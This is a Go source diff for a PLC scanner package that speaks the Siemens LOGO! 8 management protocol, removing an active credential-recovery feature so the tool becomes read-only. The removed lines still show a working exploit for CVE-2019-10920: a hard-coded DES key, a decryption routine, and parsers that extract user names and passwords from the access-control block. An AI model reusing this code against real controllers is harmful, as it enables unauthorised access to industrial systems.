@@ -1,27 +1,20 @@
-// Package logo speaks LOGO!Soft Comfort's TCP/10005 protocol to Siemens LOGO! 8
-// (0BA8) base modules, re-implemented from the client's request/response frames.
-// The scanner uses the read-only request builder and framed exchange; the
-// active "check logo-recover" additionally decrypts the access-control block.
+// Package logo speaks the read-only subset of LOGO!Soft Comfort's TCP/10005
+// protocol to Siemens LOGO! 8 (0BA8) base modules, re-implemented from the
+// client's request/response frames. It is used by the scanner's detection and
+// firmware/state enrichment only; nyxr does not decrypt or recover device
+// credentials.
 package logo
 
 import (
-	"bytes"
-	"crypto/des"
 	"encoding/binary"
 	"fmt"
 	"io"
 	"net"
-	"strings"
 	"time"
 )
 
 // Port is the LOGO!Soft Comfort management port.
 const Port = 10005
-
-// binKey is the project-file key hard-coded in LOGO!Soft Comfort
-// (LogoMath.keyForBinFile). The same key decrypts every device's access-control
-// and program blocks, which is the core of CVE-2019-10920.
-var binKey = []byte{0x13, 0x29, 0x26, 0x8c, 0x0a, 0xde, 0x72, 0x41}
 
 // BuildRequest frames one command in the TcpLogo8 request layout: a 4-byte
 // header carrying the signature, total length and request flags, eight reserved
@@ -68,89 +61,4 @@ func Exchange(conn net.Conn, cmd string, params []byte, timeout time.Duration) (
 		return result, nil, err
 	}
 	return result, body, nil
-}
-
-// Decrypt reverses the single-DES/ECB layer LOGO!Soft applies to the profile and
-// program blocks (LogoMath.symDecrypt). Triple-DES keyed K|K|K equals single DES,
-// so one DES key reproduces the client's cipher.
-func Decrypt(block []byte) ([]byte, error) {
-	if len(block) == 0 || len(block)%8 != 0 {
-		return nil, fmt.Errorf("block length %d is not a positive multiple of 8", len(block))
-	}
-	c, err := des.NewCipher(binKey)
-	if err != nil {
-		return nil, err
-	}
-	out := make([]byte, len(block))
-	for i := 0; i < len(block); i += 8 {
-		c.Decrypt(out[i:i+8], block[i:i+8])
-	}
-	return out, nil
-}
-
-// Account is one access-control profile recovered from the decrypted GetProfile
-// block. Password is the raw bytes; callers decide whether to reveal or redact.
-type Account struct {
-	Profile  string // lsc, app, web, or onboard
-	Allowed  bool   // the profile's access flag
-	User     string // configured user name
-	Password []byte
-}
-
-// profileSlots are the four 30-byte records in the 128-byte block
-// (LogoUserProfilePanel): allow flag at [0], user at [3:19], password at [19:30].
-var profileSlots = []struct {
-	Name string
-	Off  int
-}{
-	{"lsc", 4}, {"app", 34}, {"web", 64}, {"onboard", 94},
-}
-
-// Profiles parses the four access-control records from a decrypted 128-byte block.
-func Profiles(plain []byte) []Account {
-	var acc []Account
-	for _, s := range profileSlots {
-		if s.Off+30 > len(plain) {
-			break
-		}
-		rec := plain[s.Off : s.Off+30]
-		acc = append(acc, Account{
-			Profile:  s.Name,
-			Allowed:  rec[0] == 1,
-			User:     printable(rec[3:19]),
-			Password: trimNul(rec[19:30]),
-		})
-	}
-	return acc
-}
-
-// ValidProfile reports whether a decrypted block's checksum matches, which
-// confirms the decryption (and so the device generation) rather than yielding
-// garbage from an unexpected cipher.
-func ValidProfile(plain []byte) bool {
-	if len(plain) < 126 {
-		return false
-	}
-	var sum int
-	for i := range 124 {
-		sum += int(plain[i])
-	}
-	sum ^= 0xFFFF
-	return plain[124] == byte(sum>>8) && plain[125] == byte(sum)
-}
-
-func trimNul(b []byte) []byte {
-	if i := bytes.IndexByte(b, 0); i >= 0 {
-		b = b[:i]
-	}
-	return append([]byte(nil), b...)
-}
-
-func printable(b []byte) string {
-	return strings.Map(func(r rune) rune {
-		if r >= 32 && r < 127 {
-			return r
-		}
-		return -1
-	}, string(b))
 }
